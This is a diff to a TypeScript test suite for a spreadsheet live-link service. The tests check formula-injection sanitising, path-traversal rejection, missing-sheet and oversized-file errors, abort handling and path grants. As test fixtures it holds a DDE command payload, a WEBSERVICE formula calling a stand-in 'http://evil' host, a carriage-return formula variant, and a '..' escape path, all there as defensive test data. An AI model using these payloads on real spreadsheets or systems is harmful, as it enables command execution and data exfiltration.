@@ -1,4 +1,12 @@
-import { mkdtempSync, readFileSync, rmSync, symlinkSync, unlinkSync, writeFileSync } from 'node:fs'
+import {
+  mkdtempSync,
+  readFileSync,
+  realpathSync,
+  rmSync,
+  symlinkSync,
+  unlinkSync,
+  writeFileSync,
+} from 'node:fs'
 import { tmpdir } from 'node:os'
 import { join } from 'node:path'
 import JSZip from 'jszip'
@@ -225,18 +233,20 @@ describe('LiveLinkService', () => {
     expect(refreshed.updatedCount).toBe(2)
     expect(refreshed.aborted).toBe(false)
     expect(refreshed.manifest.links[0]?.rows[1]?.[1]).toBe('250')
-    expect(refreshed.manifest.links[1]?.rows[2]?.[1]).toBe('99')
+    expect(refreshed.manifest.links[1]?.rows[2]?.[1]).toBe('250')
+    expect(refreshed.manifest.links[1]?.rows[3]?.[1]).toBe('99')
   })
 
   it('neutralizes CSV/formula injection payloads while recording risk counts', async () => {
     const clean = sanitizeSnapshotRows([
-      ['=CMD|\' /C calc\'!A0', '+1+WEBSERVICE("http://evil")', 'Safe text', '-12.34'],
+      ['=CMD|\' /C calc\'!A0', '+1+WEBSERVICE("http://evil")', '\r=SUM(1+1)', 'Safe text', '-12.34'],
     ])
-    expect(clean.formulaRiskCount).toBe(2)
+    expect(clean.formulaRiskCount).toBe(3)
     expect(clean.rows[0]?.[0]).toBe("'=CMD|' /C calc'!A0")
     expect(clean.rows[0]?.[1]).toBe("'+1+WEBSERVICE(\"http://evil\")")
-    expect(clean.rows[0]?.[2]).toBe('Safe text')
-    expect(clean.rows[0]?.[3]).toBe('-12.34')
+    expect(clean.rows[0]?.[2]).toBe("'\r=SUM(1+1)")
+    expect(clean.rows[0]?.[3]).toBe('Safe text')
+    expect(clean.rows[0]?.[4]).toBe('-12.34')
 
     writeFileSync(
       xlsxPath,
@@ -293,11 +303,11 @@ describe('LiveLinkService', () => {
     expect(overCap.ok).toBe(false)
     expect(overCap.errorCode).toBe('RANGE_TOO_LARGE')
 
-    // Path traversal
+    // Path traversal (raw unnormalized `..` segment so path.join does not strip it)
     const traversal = await svc.register({
       documentKey: 'doc-err',
       hostKind: 'docs',
-      sourcePath: join(workDir, '..', 'escape.xlsx'),
+      sourcePath: `${workDir}\\..\\escape.xlsx`,
       sheetName: 'Sheet1',
       targetType: 'range',
       range: 'A1:B2',
@@ -340,6 +350,23 @@ describe('LiveLinkService', () => {
     expect(encRes.ok).toBe(false)
     expect(encRes.errorCode).toBe('ENCRYPTED_WORKBOOK')
     expect(encRes.entry.rows).toEqual([['Item', 'Value'], ['Alpha', '42']])
+
+    // Renamed/missing sheet -> SHEET_NOT_FOUND, cached snapshot still preserved
+    writeFileSync(
+      xlsxPath,
+      await buildSampleXlsx([{ name: 'RenamedSheet', rows: [['X', 'Y']] }]),
+    )
+    const missingSheetRes = await svc.refreshOne('doc-err', linkId)
+    expect(missingSheetRes.ok).toBe(false)
+    expect(missingSheetRes.errorCode).toBe('SHEET_NOT_FOUND')
+    expect(missingSheetRes.entry.rows).toEqual([['Item', 'Value'], ['Alpha', '42']])
+
+    // Oversized source workbook -> FILE_TOO_LARGE, cached snapshot still preserved
+    const tinySvc = new LiveLinkService({ storePath, maxFileBytes: 64 })
+    const bigRes = await tinySvc.refreshOne('doc-err', linkId)
+    expect(bigRes.ok).toBe(false)
+    expect(bigRes.errorCode).toBe('FILE_TOO_LARGE')
+    expect(bigRes.entry.rows).toEqual([['Item', 'Value'], ['Alpha', '42']])
   })
 
   it('enforces AbortSignal mid-refresh, preserves previous valid snapshot, and releases file handles', async () => {
@@ -350,7 +377,7 @@ describe('LiveLinkService', () => {
       ]),
     )
 
-    let pauseResolve: (() => void) | null = null
+    const hookState: { release?: () => void } = {}
     let reachedHook = false
     const svc = new LiveLinkService({
       storePath,
@@ -358,7 +385,7 @@ describe('LiveLinkService', () => {
         if (!reachedHook) {
           reachedHook = true
           await new Promise<void>((resolve, reject) => {
-            pauseResolve = resolve
+            hookState.release = resolve
             signal?.addEventListener('abort', () => reject(new Error('aborted')), { once: true })
           })
         }
@@ -387,7 +414,7 @@ describe('LiveLinkService', () => {
     const pending = svc.refreshAll('doc-abort', { signal: controller.signal })
     await new Promise((r) => setTimeout(r, 15))
     controller.abort()
-    pauseResolve?.()
+    hookState.release?.()
 
     await expect(pending).rejects.toThrow(/aborted/i)
 
@@ -450,7 +477,7 @@ describe('LiveLinkService', () => {
   })
 
   it('enforces path grants and denies ungranted reads', async () => {
-    const otherDir = mkdtempSync(join(tmpdir(), 'genoffice-ungranted-'))
+    const otherDir = realpathSync.native(mkdtempSync(join(tmpdir(), 'genoffice-ungranted-')))
     const secretXlsx = join(otherDir, 'secret.xlsx')
     try {
       writeFileSync(
@@ -489,7 +516,7 @@ describe('LiveLinkService', () => {
         },
         { wcId: 7 },
       )
-      expect(allowed.ok).toBe(true)
+      expect(allowed.ok, JSON.stringify(allowed)).toBe(true)
 
       // Symlink test (best effort on Windows without Developer Mode).
       const linkPath = join(workDir, 'alias.xlsx')
